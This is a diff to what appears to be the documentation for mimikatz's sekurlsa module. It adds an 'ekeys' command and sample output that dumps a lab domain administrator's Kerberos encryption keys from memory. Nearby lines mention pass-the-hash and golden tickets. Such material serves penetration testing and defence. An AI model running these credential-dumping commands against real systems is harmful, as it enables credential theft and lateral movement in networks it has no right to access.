@@ -19,7 +19,7 @@ Using 'sekurlsa.log' for logfile : OK
 
 The information that can be extracted depends on the version of Windows and authentication methods: [en] http://1drv.ms/1fCWkhu
 
-> Commands: [logonpasswords](#logonpasswords), [pth](#pth), [tickets](#tickets), [dpapi](#dpapi), [minidump](#minidump), [process](#process), [searchpasswords](#searchpasswords), [msv](#msv), [wdigest](#wdigest), [kerberos](#kerberos), [tspkg](#tspkg), [livessp](#livessp), [ssp](#ssp), [credman](#credman)
+> Commands: [logonpasswords](#logonpasswords), [pth](#pth), [tickets](#tickets), [ekeys](#ekeys), [dpapi](#dpapi), [minidump](#minidump), [process](#process), [searchpasswords](#searchpasswords), [msv](#msv), [wdigest](#wdigest), [kerberos](#kerberos), [tspkg](#tspkg), [livessp](#livessp), [ssp](#ssp), [credman](#credman)
 
 ## logonpasswords
 
@@ -95,6 +95,25 @@ Program : cmd /k dir \\win81.chocolate.local\test\flag.txt
 * Golden Ticket: [kerberos::golden](module-~-kerberos#golden)
 
 ## tickets
+
+## ekeys
+
+```
+mimikatz # sekurlsa::ekeys
+
+Authentication Id : 0 ; 251812 (00000000:0003d7a4)
+Session           : Interactive from 1
+User Name         : Administrateur
+Domain            : CHOCOLATE
+SID               : S-1-5-21-130452501-2365100805-3685010670-500
+
+        Key List @ 00AF9CD8
+           23 : cc36cf7a8514893efccd332446158b1a
+         -133 : cc36cf7a8514893efccd332446158b1a
+         -128 : cc36cf7a8514893efccd332446158b1a
+           24 : cc36cf7a8514893efccd332446158b1a
+         -135 : cc36cf7a8514893efccd332446158b1a
+```
 
 ## dpapi
 
